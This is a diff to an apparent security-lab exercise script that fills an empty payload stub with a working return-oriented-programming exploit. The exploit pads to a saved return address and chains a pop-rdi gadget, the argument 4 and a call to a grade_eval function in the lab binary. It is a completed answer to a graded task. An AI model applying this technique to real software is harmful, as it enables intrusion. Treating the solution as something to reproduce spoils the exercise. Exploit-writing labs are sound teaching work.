@@ -1,10 +1,14 @@
-#!/usr/bin/env python3
-"""Task 3: build the payload for attack/dark-calc-nx.
+import sys, struct
+p64 = lambda x: struct.pack("<Q", x)
 
-TODO: replace the empty payload with the bytes required by the lab.
-"""
-import sys
+offset      = 0x18
+pop_rdi     = 0x0000000000401a33
+grade_eval  = 0x0000000000401978
 
-payload = b""
+payload  = b"A" * offset
+payload += p64(pop_rdi)
+payload += p64(4)
+payload += p64(grade_eval)[:-1]   
 
-sys.stdout.buffer.write(payload)
+assert b'\n' not in payload
+sys.stdout.buffer.write(payload + b'\n')
